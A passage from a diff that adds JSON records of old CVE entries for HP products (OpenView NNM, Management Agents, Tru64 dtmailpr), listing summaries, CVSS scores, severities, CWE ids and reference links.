+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/hp/2003-q4/0019.html",
+        "http://www.securityfocus.com/bid/8859",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13467",
+        "http://archives.neohapsis.com/archives/hp/2003-q4/0019.html",
+        "http://www.securityfocus.com/bid/8859"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1494",
+      "summary": "Unspecified vulnerability in HP OpenView Network Node Manager (NNM) 6.2 and 6.4 allows remote attackers to cause a denial of service (CPU consumption) via a crafted TCP packet.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": "CWE-119",
+      "references": [
+        "http://archives.neohapsis.com/archives/hp/2003-q4/0019.html",
+        "http://www.securityfocus.com/bid/8859",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13467",
+        "http://archives.neohapsis.com/archives/hp/2003-q4/0019.html",
+        "http://www.securityfocus.com/bid/8859"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1495",
+      "summary": "Unspecified vulnerability in the non-SSL web agent in various HP Management Agent products allows local users or remote attackers to gain privileges or cause a denial of service via unknown attack vectors.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": "CWE-264",
+      "references": [
+        "http://www-1.ibm.com/services/continuity/recover1.nsf/MSS/MSS-OAR-E01-2003.1357.1",
+        "http://www.securityfocus.com/bid/8878",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13496",
+        "http://www-1.ibm.com/services/continuity/recover1.nsf/MSS/MSS-OAR-E01-2003.1357.1",
+        "http://www.securityfocus.com/bid/8878"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1496",
+      "summary": "Unspecified vulnerability in CDE dtmailpr of HP Tru64 4.0F through 5.1B allows local users to gain privileges via unknown attack vectors. NOTE: due to lack of details in the vendor advisory, it is not clear whether this is the same issue as CVE-1999-0840.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": "CWE-119",
+      "references": [
+        "http://secunia.com/advisories/9990",
+        "http://www.securityfocus.com/advisories/5973",
+        "http://www.securityfocus.com/bid/8813",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13418",
+        "http://secunia.com/advisories/9990"
       ],
       "vulnerableProducts": [],
       "isExploited": false
